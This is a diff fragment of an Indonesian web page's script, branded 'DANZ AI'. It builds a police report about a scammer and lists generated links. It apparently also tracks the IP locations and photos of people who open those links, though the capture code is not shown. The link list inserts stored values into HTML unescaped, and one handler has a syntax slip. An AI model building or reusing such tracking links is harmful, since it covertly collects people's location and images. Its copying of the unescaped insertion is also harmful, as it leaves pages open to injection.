+            teks += '\n--- KETERANGAN KEJADIAN ---\n';
+            if (dataTersimpan.length === 0) teks += 'Belum ada keterangan\n';
+            dataTersimpan.forEach((b, i) => {
+                teks += `\nBukti #${i+1}:\nNama Penipu: ${b.nama || '-'}\nKontak: ${b.kontak || '-'}\nKronologi: ${b.kronologi || '-'}\n`;
+            });
+            teks += '\n' + '='.repeat(55) + '\nDibuat oleh DANZ AI — DANZ JIR\nSERAHKAN KE KEPOLISIAN BERSAMA FOTO\n' + '='.repeat(55);
+
+            teksLaporanSiapSerah = teks;
+            document.getElementById('isiLaporan').textContent = teks;
+            document.getElementById('wadahLaporan').style.display = 'block';
+        }
+
+        function salinLaporanSiapSerah() {
+            if (!teksLaporanSiapSerah) return alert('Buat dulu!');
+            navigator.clipboard.writeText(teksLaporanSiapSerah).then(() => alert('✅ Disalin!'));
+        }
+
+        function unduhLaporanSiapSerah() {
+            if (!teksLaporanSiapSerah) return alert('Buat dulu!');
+            const blob = new Blob([teksLaporanSiapSerah], {type: 'text/plain'});
+            const a = document.createElement('a');
+            a.href = URL.createObjectURL(blob);
+            a.download = 'Laporan-DANZAI-' + new Date().toLocaleDateString('id-ID') + '.txt';
+            a.click();
+        }
+
+        function tampilkanRiwayatTautan() {
+            const wadah = document.getElementById('daftarTautan');
+            if (riwayatTautan.length === 0) {
+                wadah.innerHTML = '<em>Belum ada tautan.</em>'; return;
+            }
+            wadah.innerHTML = '';
+            riwayatTautan.forEach((t, i) => {
+                wadah.innerHTML += `
+                <div class="item-log">
+                    <strong>🔗 #${i+1} — ${t.nama}</strong> (${t.dibuat})<br>
+                    💰 ${t.nominal}<br>
+                    <span style="color:#5cf; font-size:12px; word-break:break-all;">${t.tautan}</span>
+                    <button class="btn-biru" style="padding:4px 8px; font-size:12px;" onclick="navigator.clipboard.writeText('${t.tautan}').then(()=>alert('✅ Disalin!')))">Salin</button>
+                </div>`;
+            });
+        }
+
+        function bukaTab(evt, namaTab) {
+            document.querySelectorAll('.tabkonten').forEach(t => t.classList.add('sembunyi'));
+            document.querySelectorAll('.tablinks').forEach(b => b.classList.remove('aktif'));
+            document.getElementById(namaTab).classList.remove('sembunyi');
+            evt.currentTarget.classList.add('aktif');
+        }
+
+        function perbaruiRingkasan() {
+            document.getElementById('jumlahJejak').textContent = jejakIP.length;
+            document.getElementById('jumlahFoto').textContent = fotoTersimpan.length;
+            const kotaUnik = [...new Set(jejakIP.map(d => d.kota))].filter(k => k !== '-').length;
+            document.getElementById('kotaBerbeda').textContent = kotaUnik;
+        }
+
+        function tampilkanSemuaData() {
+            tampilkanJejak(); tampilkanArsip(); tampilkanRiwayatTautan(); perbaruiRingkasan();
+        }
+    </script>
+</body>
+</html>
